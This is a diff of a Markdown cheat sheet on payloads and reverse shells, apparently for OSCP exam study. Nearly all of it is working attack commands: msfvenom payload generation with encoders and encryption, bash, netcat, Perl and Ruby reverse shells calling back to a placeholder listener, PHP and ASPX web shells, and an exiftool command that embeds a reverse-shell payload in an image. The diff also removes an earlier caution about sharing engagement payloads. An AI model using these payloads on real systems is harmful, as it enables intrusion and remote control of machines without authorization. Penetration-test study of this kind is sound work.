@@ -1,21 +1,24 @@
 ---
-title: "Payloads and reverse shells"
-tags: [oscp, reference]
+title: Payloads and reverse shells
+description: Quick reference for Payloads and reverse shells during OSCP study and
+  exam preparation.
+tags:
+  - oscp
+  - reference
 ---
 
 # Payloads and reverse shells
 
-[Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
+[[README#Practice exam workflow|Practice methodology]] · [[OSCP/Reference/00-Reference-Index|Reference index]]
 
-Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options. See [exam restrictions](../../README.md#exam-rules) before using Metasploit or Meterpreter.
+Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options. See [[README#Exam rules|exam restrictions]] before using Metasploit or Meterpreter.
 
-
-## Msfvenom
+## msfvenom
 
 ```bash
 msfvenom -l payloads                                                                                 # list available payloads
 msfvenom -p <PAYLOAD> --list-options                                                                 # list required payload options
-msfvenom -p <PAYLOAD> -e <ENCODER> -f <FORMAT> -i <COUNT> LHOST=<LHOST> LPORT=<LPORT> -o <OUTPUT>    # set encoder, output format, and iterations
+msfvenom -p <PAYLOAD> -e <ENCODER> -f <FORMAT> -i <COUNT> LHOST=<LHOST> LPORT=<LPORT> -o <OUTPUT>    # encode payload output
 
 # Linux
 msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=<LHOST> LPORT=<LPORT> -f elf -o <PAYLOAD>.elf    # Linux x86 Meterpreter reverse shell
@@ -55,7 +58,22 @@ msfvenom -p windows/shell_reverse_tcp EXITFUNC=process LHOST=<LHOST> LPORT=<LPOR
 msfvenom -p windows/shell_reverse_tcp EXITFUNC=process LHOST=<LHOST> LPORT=<LPORT> -f c -e x86/fnstenv_mov -b "<BAD_CHARS>"                                    # C shellcode with fnstenv_mov encoder
 ```
 
-Use `--list formats` and `-l encoders` to check the formats and encoders available in the installed version. In `msfconsole`, `info payload/<PAYLOAD>` describes a payload and its options; see [Metasploit payload types](Metasploit.md#module-types-and-payloads) for staged and stageless behavior. `-b` is for avoiding bad characters required by a delivery or exploit constraint; encoding and repeated iterations are not a reliable antivirus-evasion method. Do not upload client or engagement-specific payloads to public scanning services unless the engagement explicitly permits sharing them with third parties.
+### Encoders
+
+> Use to strip bad characters (`-b`) and vary the payload. Encoding is **not** reliable AV evasion on its own — modern AV catches shikata. On the exam, prefer getting onto a writable path over relying on an encoder.
+
+```bash
+msfvenom -l encoders                                                                    # list available encoders
+msfvenom -p <PAYLOAD> -e x86/shikata_ga_nai -i <COUNT> -f <FORMAT> LHOST=<LHOST> LPORT=<LPORT> -o <OUT>   # encode COUNT iterations
+msfvenom -p <PAYLOAD> -b '\x00\x0a\x0d' -e x86/shikata_ga_nai -f c LHOST=<LHOST> LPORT=<LPORT>            # exclude bad chars, C array out
+msfvenom -p <PAYLOAD> -a x64 -e x64/zutto_dekiru -i 3 -f exe -o <OUT>.exe LHOST=<LHOST> LPORT=<LPORT>     # x64 polymorphic encoder
+msfvenom -p <PAYLOAD> --encrypt aes256 --encrypt-key <KEY> --encrypt-iv <IV> -f exe LHOST=<LHOST>        # encrypt instead of encode
+```
+
+- **`-i <COUNT>`** re-encodes N times; more iterations = larger payload, diminishing returns.
+- **`-b '<BAD_CHARS>'`** lets msfvenom auto-pick an encoder that avoids those bytes; combine with `-e` to force one.
+- **`x86/shikata_ga_nai`** is the classic polymorphic x86 encoder; for x64 use `x64/zutto_dekiru`.
+- Common bad chars: `\x00` (null), `\x0a` (LF), `\x0d` (CR) — find them by comparing a crash dump to your input.
 
 ## Bash
 
@@ -68,11 +86,8 @@ bash -c 'bash -i >& /dev/tcp/<LHOST>/<LPORT> 0>&1'    # bash reverse shell throu
 
 ```bash
 nc -e /bin/sh <LHOST> <LPORT>                                                                   # netcat reverse shell with -e
-nc.exe -nvlp <LPORT> -e cmd.exe                                                                # Windows listener attached to a command prompt
 mkfifo /tmp/shell; nc <LHOST> <LPORT> 0</tmp/shell | /bin/sh >/tmp/shell 2>&1; rm /tmp/shell    # netcat reverse shell without -e
 ```
-
-The `-e` option connects a program's standard input/output to the network connection. Netcat variants differ; check the installed implementation because some omit `-e`.
 
 ## Python
 
@@ -106,7 +121,7 @@ perl -e 'use Socket;$i="<LHOST>";$p=<LPORT>;socket(S,PF_INET,SOCK_STREAM,getprot
 ruby -rsocket -e'f=TCPSocket.open("<LHOST>",<LPORT>).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'    # Ruby reverse shell
 ```
 
-## Web Shells (PHP)
+## Web shells (PHP)
 
 ```php
 <?php system($_GET['cmd']); ?>
@@ -114,7 +129,7 @@ ruby -rsocket -e'f=TCPSocket.open("<LHOST>",<LPORT>).to_i;exec sprintf("/bin/sh 
 <?php passthru($_REQUEST['cmd']); ?>
 ```
 
-## ASPX Web Shell
+## ASPX web shell
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -139,7 +154,7 @@ Response.write(o)
 %>
 ```
 
-## Exiftool (PHP in Image)
+## Exiftool (PHP in image)
 
 ```bash
 exiftool -Comment='<?php passthru("rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <LHOST> <LPORT> >/tmp/f"); ?>' shell.jpg    # embed PHP payload in image comment
